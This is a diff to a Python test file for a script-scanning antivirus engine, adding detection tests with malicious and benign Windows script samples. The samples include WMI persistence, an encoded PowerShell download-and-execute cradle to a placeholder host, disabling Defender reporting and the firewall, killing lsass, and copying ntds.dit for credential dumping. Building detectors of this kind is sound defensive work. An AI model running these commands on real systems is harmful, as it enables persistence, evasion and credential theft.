@@ -680,14 +680,34 @@ def test_full_hive_file_association_hijack_and_new_progids() -> None:
 
 
 def test_wmi_active_script_consumer_and_binding_are_persistence() -> None:
-    for token in ("ActiveScriptEventConsumer", "__FilterToConsumerBinding"):
-        content = f'Set c = GetObject("winmgmts:").Get("{token}")\n'
-        assert "persist_wmi_event" in _signals(content, "wmi.vbs"), token
+    positives = (
+        'Set c = GetObject("winmgmts:root\\subscription:ActiveScriptEventConsumer").SpawnInstance_\nc.Put_\n',
+        'Set b = GetObject("winmgmts:root\\subscription:__FilterToConsumerBinding").SpawnInstance_\nb.Put_\n',
+        'Set-WmiInstance -Namespace root/subscription -Class __EventFilter -Arguments @{Name="x"}\n',
+        'wmic /namespace:\\\\root\\subscription path __EventFilter create Name="x"\n',
+        'Register-WmiEvent -Query "SELECT * FROM __InstanceCreationEvent" -Action $a\n',
+        'mofcomp evil.mof\ninstance of __EventFilter { Name = "x"; }\n',
+    )
+    for content in positives:
+        assert "persist_wmi_event" in _signals(content, "wmi.vbs"), content
+    for content in (
+        'Set c = GetObject("winmgmts:").Get("ActiveScriptEventConsumer")\n',
+        "Get-WmiObject -Class __EventFilter -Namespace root/subscription\n",
+        "Get-CimInstance -ClassName CommandLineEventConsumer\n",
+        'Get-WmiObject -Class __EventFilter\noutput_file = "report.txt"\n',
+    ):
+        assert "persist_wmi_event" not in _signals(content, "wmi-read.vbs"), content
 
 
 def test_single_core_process_kill_flagged_but_single_svchost_not() -> None:
     assert "defense_process_kill_critical" in _signals(
         "@echo off\r\ntaskkill /f /im lsass.exe\r\n", "kill-core.bat"
+    )
+    assert "defense_process_kill_critical" in _signals(
+        "Stop-Process -Name lsass -Force\n", "kill-core.ps1"
+    )
+    assert "defense_process_kill_critical" not in _signals(
+        "Stop-Process -Name svchost -Force\n", "kill-svchost.ps1"
     )
     assert "defense_process_kill_critical" not in _signals(
         "@echo off\r\ntaskkill /f /im svchost.exe\r\n", "kill-svchost.bat"
@@ -705,6 +725,82 @@ def test_utf16be_base64_payload_is_decoded() -> None:
     blob = base64.b64encode(payload.encode("utf-16-be")).decode("ascii")
     signals = _signals(f"[Convert]::FromBase64String('{blob}')\n", "be.ps1")
     assert {"ps_frombase64", "ps_iex", "ps_download"} <= signals
+
+
+def test_base64_and_encoded_command_via_variables() -> None:
+    import base64
+
+    payload = "IEX (New-Object Net.WebClient).DownloadString('http://example.invalid/a')"
+    blob = base64.b64encode(payload.encode("utf-16-le")).decode("ascii")
+    from_b64 = f"$B64Data = '{blob}'\n[Convert]::FromBase64String($B64Data)\n"
+    assert {"ps_frombase64", "ps_iex", "ps_download"} <= _signals(from_b64, "var.ps1")
+    encoded = f"$EncCmd = '{blob}'\npowershell.exe -NoProfile -enc $EncCmd\n"
+    assert {"ps_encoded_command", "ps_iex", "ps_download"} <= _signals(encoded, "var-enc.ps1")
+    colon = f"powershell.exe -NoProfile -EncodedCommand:{blob}\n"
+    assert {"ps_encoded_command", "ps_iex", "ps_download"} <= _signals(colon, "colon.ps1")
+    # 变量赋值本身不是动态执行；普通短 Base64 输出不应触发解码规则。
+    benign_blob = base64.b64encode("Write-Output ok".encode("utf-16-le")).decode("ascii")
+    benign = f"$b = '{benign_blob}'\nWrite-Output $b\n"
+    benign_signals = _signals(benign, "benign.ps1")
+    assert "ps_frombase64" not in benign_signals
+    assert "ps_iex" not in benign_signals
+
+
+def test_powershell_char_cast_build_detected_and_trivial_codes_ignored() -> None:
+    codes = [73, 69, 88, 40, 78, 101, 119, 45, 79, 98, 106, 101, 99, 116, 41, 46, 68, 111, 119, 110, 108, 111, 97, 100]
+    script = "IEX (" + " + ".join(f"[char]{code}" for code in codes) + ")\n"
+    signals = _signals(script, "char.ps1")
+    assert "obf_chr_build" in signals
+    assert "obf_dynamic_exec" in signals
+    benign = "".join(f"[char]10 + [char]13 + [char]32 + [char]34; " for _ in range(10)) + "\n"
+    assert "obf_chr_build" not in _signals(benign, "chars.ps1")
+
+
+def test_mppreference_numeric_switches_and_firewall_colon_false() -> None:
+    for content in (
+        "Set-MpPreference -MAPSReporting 0\n",
+        "Set-MpPreference -SubmitSamplesConsent 2\n",
+        "Set-MpPreference -PUAProtection Disabled\n",
+    ):
+        assert "ps_defender_exclusion" in _signals(content, "mp.ps1"), content
+    for content in (
+        "Set-MpPreference -MAPSReporting 2\n",
+        "Set-MpPreference -SubmitSamplesConsent 1\n",
+        "Set-MpPreference -PUAProtection 1\n",
+    ):
+        assert "ps_defender_exclusion" not in _signals(content, "mp-ok.ps1"), content
+    assert "defense_firewall_disable" in _signals(
+        "Set-NetFirewallProfile -Profile Domain,Public,Private -Enabled:$false\n", "fw.ps1"
+    )
+    assert "defense_firewall_disable" not in _signals(
+        "Set-NetFirewallProfile -Profile Domain -Enabled:$true\n", "fw-ok.ps1"
+    )
+
+
+def test_ps_curl_wget_alias_and_esentutl_credential_dump() -> None:
+    assert "ps_download" in _signals(
+        "curl https://example.invalid/a.ps1 -OutFile a.ps1\n", "dl.ps1"
+    )
+    assert "ps_download" in _signals(
+        "wget https://example.invalid/a.ps1 -OutFile a.ps1\n", "dl.ps1"
+    )
+    assert "ps_download" not in _signals(
+        "curl http://example.invalid/a -o a.bin\n", "dl.bat"
+    )
+    assert "credential_dump" in _signals(
+        r"esentutl.exe /y C:\Windows\NTDS\ntds.dit /d C:\temp\ntds.dit" "\r\n", "dump.bat"
+    )
+    assert "credential_dump" not in _signals(
+        r"esentutl.exe /g C:\temp\other.edb" "\r\n", "check.bat"
+    )
+
+
+def test_vbs_shell_application_shellexecute_is_flagged() -> None:
+    content = (
+        'Set sh = CreateObject("Shell.Application")\r\n'
+        'sh.ShellExecute "powershell.exe", "-enc SQBFAFgA", "", "open", 0\r\n'
+    )
+    assert "vbs_ie_auto" in _signals(content, "exec.vbs")
 
 
 def test_credential_dump_patterns_and_benign_exclusions() -> None:
@@ -801,6 +897,11 @@ def test_eval_decode_only_when_decoded_result_executes() -> None:
 def test_round3_rules_rust_and_python_parity() -> None:
     if not _rust_script_ready():
         pytest.skip("Rust dreamav-core script.scan 尚未构建")
+    import base64
+
+    payload = "IEX (New-Object Net.WebClient).DownloadString('http://example.invalid/a')"
+    blob = base64.b64encode(payload.encode("utf-16-le")).decode("ascii")
+    codes = [73, 69, 88, 40, 78, 101, 119, 45, 79, 98, 106, 101, 99, 116, 41, 46, 68, 111, 119, 110, 108, 111, 97, 100]
     samples = (
         ("powershell -ec " + "A" * 60, "enc.ps1"),
         ("iwr http://example.invalid/a | iex", "alias.ps1"),
@@ -813,6 +914,27 @@ def test_round3_rules_rust_and_python_parity() -> None:
             "defender.bat",
         ),
         ('<html><script>eval(atob("YWxlcnQoMSk="));</script></html>', "eval.hta"),
+        (f"$B64Data = '{blob}'\n[Convert]::FromBase64String($B64Data)\n", "var.ps1"),
+        (f"$EncCmd = '{blob}'\npowershell.exe -NoProfile -enc $EncCmd\n", "var-enc.ps1"),
+        (f"powershell.exe -NoProfile -EncodedCommand:{blob}\n", "colon.ps1"),
+        ("IEX (" + " + ".join(f"[char]{code}" for code in codes) + ")\n", "char.ps1"),
+        ("Set-MpPreference -MAPSReporting 0\n", "mp.ps1"),
+        ("Set-NetFirewallProfile -Profile Domain -Enabled:$false\n", "fw.ps1"),
+        ("Stop-Process -Name lsass -Force\n", "kill.ps1"),
+        ("curl https://example.invalid/a.ps1 -OutFile a.ps1\n", "dl.ps1"),
+        (r"esentutl.exe /y C:\Windows\NTDS\ntds.dit /d C:\temp\ntds.dit" "\n", "dump.bat"),
+        (
+            'Set b = GetObject("winmgmts:root\\subscription:__FilterToConsumerBinding").SpawnInstance_\nb.Put_\n',
+            "wmi.vbs",
+        ),
+        (
+            'Set c = GetObject("winmgmts:").Get("ActiveScriptEventConsumer")\n',
+            "wmi-read.vbs",
+        ),
+        (
+            'Set sh = CreateObject("Shell.Application")\r\nsh.ShellExecute "calc.exe", "", "", "open", 0\r\n',
+            "exec.vbs",
+        ),
     )
     for text, name in samples:
         rust_result = scripts.analyze(text.encode("utf-8"), name)
